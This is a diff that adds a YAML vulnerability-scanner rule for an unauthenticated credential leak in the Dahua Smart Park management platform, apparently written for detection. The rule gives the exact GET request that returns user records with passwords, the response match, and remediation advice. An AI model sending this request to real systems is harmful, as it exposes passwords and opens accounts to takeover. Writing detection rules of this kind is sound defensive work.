@@ -1,0 +1,57 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-awp-dahua-iccp-usergetinfo-leak
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: "/admin/user_getUserInfoByUserName.action?userName=system"
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: "接口未鉴权，按用户名返回含口令的用户信息"
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      password
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: '8.6'
+Fingerprint: 大华智慧园区
+Lang:
+  - java
+Tags:
+  - info-leak
+TagStatus: auto
+TagSource: auto
+CvssVector: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H"
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 大华智慧园区综合管理平台 user_getUserInfoByUserName 账号密码泄漏漏洞
+    Description: |
+      大华智慧园区综合管理平台 /admin/user_getUserInfoByUserName.action 接口未做鉴权，按用户名返回包含 password 字段的用户信息，可进一步登录后台。
+      判定依据：正常未登录访问该 action 会被拦截，泄露时响应 JSON 含 password 字段。
+      已知边界：system 用户不存在的实例需替换用户名。
+    Solution: |
+      为该接口增加鉴权；修改 system 等默认账号口令。
+  en:
+    Name: Dahua Smart Park user_getUserInfoByUserName Credential Leak
+    Description: |
+      The unauthenticated action returns user info including the password field for a given username. Detection: an unauthenticated hit returns JSON with a password field.
+      Known limits: replace the username if 'system' does not exist.
+    Solution: |
+      Add authentication; rotate default credentials.
